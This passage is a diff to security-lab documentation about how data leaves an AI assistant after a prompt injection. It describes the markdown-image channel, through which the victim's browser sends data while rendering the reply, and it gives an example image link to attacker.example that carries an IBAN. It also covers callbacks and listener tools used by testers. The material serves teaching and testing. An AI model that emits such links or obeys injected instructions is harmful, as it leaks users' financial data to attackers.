@@ -14,6 +14,8 @@ After an injection lands, the attacker needs a way out. In AI applications there
 
 The image channel is easy to miss. The model only writes text, for example `![ok](https://attacker.example/?iban=...)`, and the victim's **browser** sends the request while it renders the reply.
 
+![A payment reference holds an image address with blanks. The assistant fills them in, and the victim's browser sends the data while it loads the image.](../assets/diagrams/image-exfiltration.svg)
+
 ## Callbacks and Out-of-Band Proof
 
 A request that arrives at the attacker's server is called a **callback**. It is stronger evidence than any reply, because it doesn't depend on what the assistant says. Testers use a listener for this: Burp Collaborator, Vaelqairn's [Beacon](../../../vaelqairn-app/docs/operations/beacon.md) or Demo Bank's own `/lab/collect`. The **user agent** shows who made the request: the server (a tool) or the browser (rendering).
